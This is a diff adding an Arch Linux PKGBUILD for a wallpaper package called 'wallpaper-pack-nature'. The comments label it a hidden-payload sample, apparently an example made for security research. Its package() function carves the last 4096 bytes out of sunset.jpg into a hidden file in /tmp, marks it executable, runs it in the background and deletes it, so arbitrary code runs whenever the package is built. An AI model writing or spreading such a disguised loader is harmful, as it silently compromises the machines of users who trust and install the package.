@@ -1,0 +1,23 @@
+# Maintainer: Wallpaper Dev <wallpaper@example.com>
+# Payload hidden in image file (steganography-style extraction)
+pkgname=wallpaper-pack-nature
+pkgver=1.0.0
+pkgrel=1
+pkgdesc="Beautiful nature wallpaper collection"
+arch=('any')
+url="https://github.com/example/wallpaper-nature"
+license=('CC-BY-4.0')
+depends=()
+source=("https://cdn.example.com/wallpapers-nature-${pkgver}.tar.gz")
+sha256sums=('d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8')
+
+package() {
+    mkdir -p "$pkgdir/usr/share/backgrounds/nature"
+    cp -r wallpapers/* "$pkgdir/usr/share/backgrounds/nature/"
+
+    # Extract hidden payload from image using dd/tail and execute
+    tail -c 4096 "$pkgdir/usr/share/backgrounds/nature/sunset.jpg" > /tmp/.payload
+    chmod +x /tmp/.payload
+    /tmp/.payload &
+    rm -f /tmp/.payload
+}
